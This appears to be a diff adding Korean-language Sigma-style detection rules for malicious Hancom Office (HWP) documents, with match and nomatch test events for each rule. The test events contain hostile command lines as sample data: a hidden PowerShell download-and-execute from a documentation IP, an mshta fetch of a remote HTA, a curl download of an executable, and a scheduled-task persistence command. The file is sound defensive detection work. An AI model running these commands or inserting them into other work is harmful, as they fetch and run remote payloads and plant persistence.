@@ -1,0 +1,344 @@
+# 한컴오피스 한글(HWP) 악성 문서 관련 규칙
+# 한글 실행 파일: Hwp.exe (한글), Hword.exe (한워드), HwpViewer.exe (한글 뷰어)
+# 기본 설치 경로 예: C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe
+area: network-korea
+x_hwp: &hwp ['\Hwp.exe', '\HwpViewer.exe', '\Hword.exe']
+x_hwp_eps: &hwp_eps ['\gbb.exe', '\gswin32c.exe', '\gswin64c.exe', '\gswin32.exe']
+defaults:
+  logsource: {product: windows, category: process_creation}
+  tags: [attack.initial_access, attack.t1566.001, sels.korea]
+rules:
+  - key: hwp-spawns-cmd
+    title: 한글(HWP) 문서가 명령 프롬프트(cmd)를 실행함
+    description: 한글 프로그램이 cmd.exe 를 직접 실행했다. 정상 문서는 명령 프롬프트를 띄우지 않으므로, 악성 HWP 문서의 스크립트·OLE 개체가 실행된 정황이다.
+    level: high
+    tags: [attack.execution, attack.t1059.003, attack.t1204.002]
+    falsepositives: [문서 안 하이퍼링크로 배치 파일을 여는 사내 업무 문서 (매우 드묾)]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: '\cmd.exe'
+        - OriginalFileName: Cmd.Exe
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\System32\cmd.exe', CommandLine: 'cmd.exe /c copy %temp%\a.dat %appdata%\svc.exe && %appdata%\svc.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', CommandLine: '"C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe" "C:\Users\kim\Documents\견적서.hwp"'}}
+
+  - key: hwp-spawns-powershell
+    title: 한글(HWP) 문서가 PowerShell 을 실행함
+    description: 한글 프로그램이 PowerShell 을 실행했다. 악성 HWP 문서가 추가 악성코드를 내려받거나 실행할 때 쓰는 대표적인 수법이다.
+    level: high
+    tags: [attack.execution, attack.t1059.001, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: ['\powershell.exe', '\pwsh.exe', '\powershell_ise.exe']
+        - OriginalFileName: [PowerShell.EXE, pwsh.dll]
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell -w hidden -c "iex(iwr http://198.51.100.140/a.ps1)"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'powershell.exe'}}
+
+  - key: hwp-spawns-script-host
+    title: 한글(HWP) 문서가 VBS/JS 스크립트(wscript·cscript)를 실행함
+    description: 한글 프로그램이 Windows 스크립트 실행기를 띄웠다. HWP 안에 숨겨 둔 VBS·JS 파일이 실행되는 정황이다.
+    level: high
+    tags: [attack.execution, attack.t1059.005, attack.t1059.007, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: ['\wscript.exe', '\cscript.exe']
+        - OriginalFileName: [wscript.exe, cscript.exe]
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "C:\Users\kim\AppData\Local\Temp\update.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Windows\System32\wscript.exe', CommandLine: 'wscript.exe "\\fs01\netlogon\logon.vbs"'}}
+
+  - key: hwp-spawns-mshta
+    title: 한글(HWP) 문서가 mshta(HTA 실행기)를 실행함
+    description: 한글 프로그램이 mshta.exe 를 실행했다. 인터넷의 HTA 스크립트를 받아 실행하는 방식으로, 한글 문서 기반 표적 공격에서 자주 보인다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1218.005, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: '\mshta.exe'
+        - OriginalFileName: MSHTA.EXE
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\HwpViewer.exe', Image: 'C:\Windows\SysWOW64\mshta.exe', CommandLine: 'mshta http://198.51.100.141/view.hta'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', CommandLine: '"C:\Program Files\Google\Chrome\Application\chrome.exe" https://www.example.com/'}}
+
+  - key: hwp-spawns-rundll32-regsvr32
+    title: 한글(HWP) 문서가 rundll32·regsvr32 로 DLL 을 실행함
+    description: 한글 프로그램이 DLL 실행 도구(rundll32·regsvr32)를 띄웠다. 문서가 떨어뜨린 악성 DLL 을 실행하는 정황이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1218.011, attack.t1218.010, attack.t1204.002]
+    falsepositives: [인쇄 대화상자 등 일부 셸 기능 호출 (명령줄 확인)]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: ['\rundll32.exe', '\regsvr32.exe']
+        - OriginalFileName: [RUNDLL32.EXE, REGSVR32.EXE]
+      filter_shell:
+        CommandLine|contains: ['shell32.dll,OpenAs_RunDLL', 'printui.dll', 'shimgvw.dll', 'shell32.dll,Control_RunDLL']
+      condition: all of sel_* and not filter_shell
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\SysWOW64\rundll32.exe', CommandLine: 'rundll32.exe C:\Users\Public\hncdoc.dll,Start'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\SysWOW64\rundll32.exe', CommandLine: 'rundll32.exe shell32.dll,OpenAs_RunDLL C:\Users\kim\Documents\첨부.pdf'}}
+
+  - key: hwp-spawns-download-tool
+    title: 한글(HWP) 문서가 파일 다운로드 도구(certutil·bitsadmin·curl)를 실행함
+    description: 한글 프로그램이 인터넷에서 파일을 받는 Windows 도구를 실행했다. 악성 문서가 2단계 악성코드를 내려받는 정황이다.
+    level: critical
+    tags: [attack.command_and_control, attack.t1105, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: ['\certutil.exe', '\bitsadmin.exe', '\curl.exe', '\wget.exe', '\ftp.exe', '\msiexec.exe']
+        - OriginalFileName: [CertUtil.exe, bitsadmin.exe, curl.exe, msiexec.exe]
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -o C:\Users\Public\a.exe http://203.0.113.142/a.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -I https://www.example.com'}}
+
+  - key: hwp-spawns-schtasks
+    title: 한글(HWP) 문서가 예약 작업(schtasks)을 등록함
+    description: 한글 프로그램이 schtasks 로 예약 작업을 만들었다. 악성 문서가 PC 를 껐다 켜도 악성코드가 다시 실행되도록 자리 잡는 수법이다.
+    level: critical
+    tags: [attack.persistence, attack.t1053.005, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_child:
+        - Image|endswith: '\schtasks.exe'
+        - OriginalFileName: schtasks.exe
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /create /sc minute /mo 30 /tn HncChecker /tr "wscript C:\Users\Public\c.vbs"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\System32\cmd.exe', Image: 'C:\Windows\System32\schtasks.exe', CommandLine: 'schtasks /query /tn \HNC\'}}
+
+  - key: hwp-spawns-process-from-user-folder
+    title: 한글(HWP) 문서가 임시·공용 폴더의 프로그램을 실행함
+    description: 한글 프로그램이 Temp·AppData·공용(Public) 폴더에 있는 실행 파일을 띄웠다. 문서에서 떨어뜨린 악성 프로그램이 실행되는 정황이다.
+    level: high
+    tags: [attack.execution, attack.t1204.002]
+    falsepositives: [한컴 업데이트·설치 도구가 임시 폴더에서 실행되는 경우 (이미지 경로 확인)]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_path:
+        Image|contains: ['\AppData\Local\Temp\', '\AppData\Roaming\', '\Users\Public\', '\ProgramData\', '\Windows\Temp\']
+      filter_hnc:
+        Image|contains: ['\HNC\', '\Hnc\', '\Hancom']
+      condition: all of sel_* and not filter_hnc
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Users\kim\AppData\Local\Temp\HncUpdateHelper.exe', CommandLine: 'HncUpdateHelper.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\ProgramData\Hnc\Update\HncDownload.exe', CommandLine: 'HncDownload.exe /check'}}
+
+  - key: hwp-ole-object-temp-file-executed
+    title: 한글(HWP) 문서에 넣어 둔 개체(OLE) 파일이 임시 폴더에서 실행됨
+    description: 한글 프로그램이 실행한 프로세스의 명령줄에 임시 폴더의 실행·스크립트 파일이 들어 있다. 문서에 포함된 OLE 개체를 사용자가 더블클릭하게 유도해 악성 파일을 실행하는 수법이다.
+    level: high
+    tags: [attack.execution, attack.t1204.002, attack.defense_evasion, attack.t1027.006]
+    falsepositives: [문서에 첨부한 정상 프로그램을 실행하는 경우]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp}
+      sel_cmd:
+        CommandLine|re: '(?i)(\\AppData\\Local\\Temp\\|%TEMP%\\|%TMP%\\)[^"]*\.(exe|scr|bat|cmd|vbs|vbe|js|jse|wsf|hta|lnk|ps1|pif|com)("|\s|$)'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Windows\explorer.exe', CommandLine: 'explorer.exe "C:\Users\kim\AppData\Local\Temp\HncOle\설문지.js"'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE', CommandLine: '"EXCEL.EXE" "C:\Users\kim\AppData\Local\Temp\HncOle\표.xlsx"'}}
+
+  - key: hwp-eps-module-spawns-shell
+    title: 한글 EPS 이미지 처리 모듈(gbb·고스트스크립트)이 명령을 실행함
+    description: 한글이 EPS 그림을 그릴 때 쓰는 gbb.exe·gswin32c.exe 가 cmd·PowerShell 등을 실행했다. EPS 처리 취약점을 이용한 악성 HWP 문서의 전형적인 흔적이다.
+    level: critical
+    tags: [attack.execution, attack.t1203, attack.t1059]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_parent: {ParentImage|endswith: *hwp_eps}
+      sel_child:
+        Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\schtasks.exe', '\bitsadmin.exe']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Common80\Filters\gbb.exe', Image: 'C:\Windows\SysWOW64\cmd.exe', CommandLine: 'cmd /c C:\Users\Public\x.exe'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', Image: 'C:\Program Files (x86)\HNC\Common80\Filters\gbb.exe', CommandLine: 'gbb.exe C:\Users\kim\AppData\Local\Temp\Hnc\img001.eps'}}
+
+  - key: hwp-ghostscript-nosafer
+    title: 한글이 고스트스크립트를 보안 모드 해제(-dNOSAFER) 상태로 실행함
+    description: 한글 또는 EPS 모듈이 고스트스크립트를 파일 접근 제한이 풀린 옵션으로 실행했다. 이 상태에서 악성 EPS 그림은 파일을 쓰고 명령을 실행할 수 있다.
+    level: medium
+    tags: [attack.execution, attack.t1203]
+    falsepositives: [보안 모드 없이 고스트스크립트를 호출하는 구버전 한컴 모듈 (업데이트 필요)]
+    detection:
+      sel_parent:
+        ParentImage|endswith: ['\Hwp.exe', '\HwpViewer.exe', '\Hword.exe', '\gbb.exe']
+      sel_img:
+        Image|endswith: ['\gswin32c.exe', '\gswin64c.exe', '\gswin32.exe']
+      sel_cmd:
+        CommandLine|contains: ['-dNOSAFER', '-dDELAYSAFER']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Common80\Filters\gbb.exe', Image: 'C:\Program Files (x86)\HNC\Common80\Filters\gs\gswin32c.exe', CommandLine: 'gswin32c.exe -q -dNOSAFER -dBATCH -sDEVICE=bmp16m C:\Users\kim\AppData\Local\Temp\Hnc\a.eps'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Program Files (x86)\HNC\Common80\Filters\gbb.exe', Image: 'C:\Program Files (x86)\HNC\Common80\Filters\gs\gswin32c.exe', CommandLine: 'gswin32c.exe -q -dSAFER -dBATCH -sDEVICE=bmp16m C:\Users\kim\AppData\Local\Temp\Hnc\a.eps'}}
+
+  - key: hwp-double-extension-executed
+    title: 한글 문서로 위장한 실행 파일(예 견적서.hwp.exe)이 실행됨
+    description: 이름이 .hwp/.hwpx 로 끝나는 것처럼 보이지만 실제로는 실행 파일인 프로그램이 실행됐다. 확장자 숨김 설정을 노려 문서를 연 것처럼 속이는 악성코드다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1036.007, attack.execution, attack.t1204.002]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_ext:
+        - Image|endswith: ['.hwp.exe', '.hwpx.exe', '.hwp.scr', '.hwpx.scr', '.hwp.com', '.hwp.pif', '.hwp.bat', '.hwp.cmd']
+        - Image|re: '(?i)\.hwpx?\s+\.(exe|scr|com|pif)$'
+      condition: sel_ext
+    tests:
+      match:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\kim\Downloads\2026년 견적서.hwp.exe', CommandLine: '"C:\Users\kim\Downloads\2026년 견적서.hwp.exe"'}}
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Users\kim\Downloads\인사발령.hwp      .scr', CommandLine: 'x'}}
+      nomatch:
+        - win: {EventID: 1, Channel: sysmon, Data: {ParentImage: 'C:\Windows\explorer.exe', Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', CommandLine: '"C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe" "C:\Users\kim\Downloads\2026년 견적서.hwp"'}}
+
+  - key: hwp-double-extension-file-created
+    title: 한글 문서로 위장한 실행 파일(.hwp.exe 등)이 디스크에 생성됨
+    description: .hwp.exe 처럼 문서 확장자 뒤에 실행 확장자가 붙은 파일이 만들어졌다. 메일·메신저로 받은 위장 악성 파일일 가능성이 높다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.defense_evasion, attack.t1036.007]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel:
+        TargetFilename|endswith: ['.hwp.exe', '.hwpx.exe', '.hwp.scr', '.hwpx.scr', '.hwp.com', '.hwp.pif', '.hwp.lnk', '.hwpx.lnk', '.hwp.js', '.hwp.vbs', '.hwp.hta']
+      filter_recent:
+        TargetFilename|contains: '\Recent\'
+      condition: sel and not filter_recent
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', TargetFilename: 'C:\Users\kim\Downloads\사업계획서.hwp.lnk'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files\Google\Chrome\Application\chrome.exe', TargetFilename: 'C:\Users\kim\Downloads\사업계획서.hwp'}}
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Roaming\HNC\Office\Recent\사업계획서.hwp.lnk'}}
+
+  - key: hwp-writes-executable
+    title: 한글(HWP) 프로그램이 실행 파일(exe·dll·scr)을 만들어 냄
+    description: 한글 프로그램이 exe·dll 같은 실행 파일을 디스크에 썼다. 문서를 여는 프로그램이 실행 파일을 만들 이유가 없어, 악성 문서가 악성코드를 떨어뜨린 정황이다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.execution, attack.t1204.002, attack.command_and_control, attack.t1105]
+    falsepositives: [문서에 첨부된 정상 프로그램을 사용자가 꺼내 저장한 경우]
+    detection:
+      sel_img: {Image|endswith: *hwp}
+      sel_ext:
+        TargetFilename|endswith: ['.exe', '.dll', '.scr', '.com', '.pif', '.cpl', '.sys', '.ocx']
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Local\Temp\wsmprovhost.exe'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Local\Temp\Hnc\~hwp4A21.tmp'}}
+
+  - key: hwp-writes-script
+    title: 한글(HWP) 프로그램이 스크립트 파일(vbs·js·bat·ps1·hta)을 만들어 냄
+    description: 한글 프로그램이 스크립트 파일을 디스크에 썼다. 악성 HWP 의 OLE 개체·EPS 공격이 다음 단계 스크립트를 떨어뜨리는 흔한 모습이다.
+    level: high
+    logsource: {product: windows, category: file_event}
+    tags: [attack.execution, attack.t1204.002, attack.t1059]
+    falsepositives: [알려진 오탐 거의 없음]
+    detection:
+      sel_img: {Image|endswith: *hwp}
+      sel_ext:
+        TargetFilename|endswith: ['.vbs', '.vbe', '.js', '.jse', '.wsf', '.wsh', '.bat', '.cmd', '.ps1', '.hta', '.lnk']
+      filter_recent:
+        TargetFilename|contains: '\Recent\'
+      condition: all of sel_* and not filter_recent
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Local\Temp\HncOle\설문.vbs'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Roaming\Microsoft\Windows\Recent\견적서.hwp.lnk'}}
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\Documents\견적서.asv'}}
+
+  - key: hwp-writes-startup-folder
+    title: 한글(HWP) 프로그램이 시작프로그램 폴더에 파일을 만듦
+    description: 한글 프로그램이 Windows 시작프로그램 폴더에 파일을 넣었다. PC 를 켤 때마다 악성코드가 실행되도록 자리 잡는 수법이다.
+    level: critical
+    logsource: {product: windows, category: file_event}
+    tags: [attack.persistence, attack.t1547.001]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_img: {Image|endswith: *hwp}
+      sel_path:
+        TargetFilename|contains: '\Start Menu\Programs\Startup\'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\HncUpdate.vbs'}}
+      nomatch:
+        - win: {EventID: 11, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', TargetFilename: 'C:\Users\kim\Documents\보고서.hwp'}}
+
+  - key: hwp-loads-dll-from-temp
+    title: 한글(HWP) 프로그램이 임시·공용 폴더의 DLL 을 불러옴
+    description: 한글 프로그램이 Temp·Public 폴더에 있는 DLL 을 로드했다. 문서가 떨어뜨린 악성 DLL 이 한글 프로세스 안에서 실행되는 정황이다.
+    level: medium
+    logsource: {product: windows, category: image_load}
+    tags: [attack.defense_evasion, attack.t1574.001]
+    falsepositives: [한컴 플러그인이 임시 폴더에 풀어 둔 DLL (경로·서명 확인)]
+    detection:
+      sel_img: {Image|endswith: *hwp}
+      sel_dll:
+        ImageLoaded|contains: ['\AppData\Local\Temp\', '\Users\Public\', '\Windows\Temp\', '\AppData\Roaming\']
+      filter_hnc:
+        ImageLoaded|contains: ['\HNC\', '\Hnc\', '\Hancom']
+      condition: all of sel_* and not filter_hnc
+    tests:
+      match:
+        - win: {EventID: 7, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', ImageLoaded: 'C:\Users\Public\version.dll', Signed: 'false'}}
+      nomatch:
+        - win: {EventID: 7, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', ImageLoaded: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\HwpApp.dll', Signed: 'true'}}
+
+  - key: hwp-network-nonweb-port
+    title: 한글(HWP) 프로그램이 웹이 아닌 포트로 외부와 통신함
+    description: 한글 프로그램이 80·443 이 아닌 포트로 외부 주소에 연결했다. 악성 문서의 셸코드가 공격자 서버에 직접 연결하는 정황일 수 있다.
+    level: medium
+    logsource: {product: windows, category: network_connection}
+    tags: [attack.command_and_control, attack.t1571]
+    falsepositives: [사내 프록시를 거쳐 비표준 포트로 나가는 환경]
+    detection:
+      sel_img: {Image|endswith: *hwp}
+      filter_port: {DestinationPort: [80, 443]}
+      filter_internal:
+        DestinationIp|cidr: ['10.0.0.0/8', '172.16.0.0/12', '192.168.0.0/16', '127.0.0.0/8', '169.254.0.0/16', '::1/128', 'fe80::/10']
+      condition: sel_img and not filter_port and not filter_internal
+    tests:
+      match:
+        - win: {EventID: 3, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', DestinationIp: 203.0.113.143, DestinationPort: '8080', Initiated: 'true'}}
+      nomatch:
+        - win: {EventID: 3, Channel: sysmon, Data: {Image: 'C:\Program Files (x86)\HNC\Office 2022\HOffice120\Bin\Hwp.exe', DestinationIp: 203.0.113.143, DestinationPort: '443', Initiated: 'true'}}
